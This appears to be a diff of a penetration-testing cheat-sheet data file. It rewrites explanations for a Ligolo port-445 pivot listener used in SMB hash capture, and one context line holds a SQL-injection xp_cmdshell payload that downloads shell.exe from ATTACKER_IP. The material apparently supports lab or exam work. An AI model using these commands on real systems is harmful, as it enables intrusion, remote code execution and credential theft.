@@ -5508,7 +5508,7 @@
     "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
     "client": "ligolo",
     "workflow": true,
-    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set Callback IP on this card to that pivot host’s internal address. Port 445 forwards to Kali.",
+    "explanation": "Only if TCP 445 is free on the pivot agent. MS01 already runs Windows SMB on 445, so this listener cannot bind there; stopping Kali’s 445 server does not help. For HTTP file transfers, use port 8081 instead. For SMB hash capture, use a different pivot with free port 445 or a direct route to Kali; then edit the UNC address to that reachable host.",
     "section": "CAPTURE",
     "route": [
      "Writable share"
@@ -5943,7 +5943,7 @@
     "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
     "client": "ligolo",
     "workflow": true,
-    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set Callback IP on this card to that pivot host’s internal address. Port 445 forwards to Kali.",
+    "explanation": "Only if TCP 445 is free on the pivot agent. MS01 already runs Windows SMB on 445, so this listener cannot bind there; stopping Kali’s 445 server does not help. For HTTP file transfers, use port 8081 instead. For SMB hash capture, use a different pivot with free port 445 or a direct route to Kali; then edit the UNC address to that reachable host.",
     "section": "OPTIONAL HASH CAPTURE",
     "route": "0 · Low privilege"
    },
@@ -8315,7 +8315,7 @@
     "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
     "client": "ligolo",
     "workflow": true,
-    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set Callback IP on this card to that pivot host’s internal address. Port 445 forwards to Kali."
+    "explanation": "Only if TCP 445 is free on the pivot agent. MS01 already runs Windows SMB on 445, so this listener cannot bind there; stopping Kali’s 445 server does not help. For HTTP file transfers, use port 8081 instead. For SMB hash capture, use a different pivot with free port 445 or a direct route to Kali; then edit the UNC address to that reachable host."
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
@@ -9721,7 +9721,7 @@
     "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
     "client": "ligolo",
     "workflow": true,
-    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set Callback IP on this card to that pivot host’s internal address. Port 445 forwards to Kali."
+    "explanation": "Only if TCP 445 is free on the pivot agent. MS01 already runs Windows SMB on 445, so this listener cannot bind there; stopping Kali’s 445 server does not help. For HTTP file transfers, use port 8081 instead. For SMB hash capture, use a different pivot with free port 445 or a direct route to Kali; then edit the UNC address to that reachable host."
    },
    {
     "cmd": "'; EXEC xp_cmdshell 'powershell -c iwr http://ATTACKER_IP:8081/shell.exe -OutFile %TEMP%\\s.exe';-- -",
